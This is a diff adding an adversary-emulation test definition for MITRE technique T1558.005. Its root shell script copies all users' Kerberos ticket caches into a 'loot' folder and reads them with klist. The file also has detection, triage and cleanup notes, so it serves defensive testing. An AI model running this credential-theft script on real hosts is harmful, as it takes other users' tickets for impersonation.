@@ -1,0 +1,61 @@
+attack_technique: T1558.005
+display_name: 'Steal or Forge Kerberos Tickets: Ccache Files'
+tactics:
+  - credential-access
+description: Adversaries steal Kerberos ticket caches (ccache files) from Linux and macOS hosts and reuse the tickets
+  to authenticate as their owners (pass the ticket).
+defenses:
+  - KEYRING or KCM ticket caches instead of files where possible, and short ticket lifetimes.
+  - Alerting on reads of ticket caches by other users and on tickets used from unexpected hosts.
+tests:
+  - id: 2d682f5b-2616-5976-a486-05347cf01167
+    name: Kerberos ticket caches of logged-on users copied and read with klist
+    description: As root, copies every file-based Kerberos ticket cache it finds (/tmp/krb5cc_*, SSSD's caches) into
+      a private folder and lists the tickets in each copy with klist via KRB5CCNAME, the way intruders on a domain-joined
+      Linux host take other users' tickets to pass them elsewhere. The copies are deleted afterwards.
+    source:
+      type: original
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v klist >/dev/null 2>&1 && ls /tmp/krb5cc_* /var/lib/sss/db/ccache_* > /dev/null 2>&1
+        shell: sh
+        description: klist is installed and at least one file-based ticket cache exists (a domain-joined host where
+          a user has logged on or run kinit)
+    execute:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1558.005
+        umask 077; rm -rf "$d"; mkdir -p "$d/loot" || exit 1
+        n=0
+        for f in /tmp/krb5cc_* /var/lib/sss/db/ccache_*; do
+          [ -f "$f" ] || continue
+          cp -p "$f" "$d/loot/" && n=$((n+1))
+        done
+        echo "ticket caches copied: $n"
+        [ "$n" -ge 1 ] || { echo "no file-based Kerberos ticket caches were found"; exit 1; }
+        for f in "$d"/loot/*; do
+          echo "== $(basename "$f")"
+          KRB5CCNAME="FILE:$f" klist 2>&1 | grep -Ei "principal|krbtgt|valid starting" | head -n 6
+        done
+    success_criteria: At least one ticket cache is copied and klist reads its tickets from the copy.
+    cleanup:
+      shell: sh
+      command: rm -rf /tmp/simtest-T1558.005
+      verify: '[ ! -e /tmp/simtest-T1558.005 ]'
+    analyst_notes:
+      triage: Reads or copies of /tmp/krb5cc_* or /var/lib/sss/db/ccache_* by processes other than the owning user's
+        Kerberos tools and sssd, KRB5CCNAME set to files in unusual places, and the same tickets later used from another
+        host (Kerberos service requests whose client address differs from the ticket's).
+      false_positives: Backup software may read /tmp; reads by root shells or scripts, followed by Kerberos use, are
+        the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1558/005/
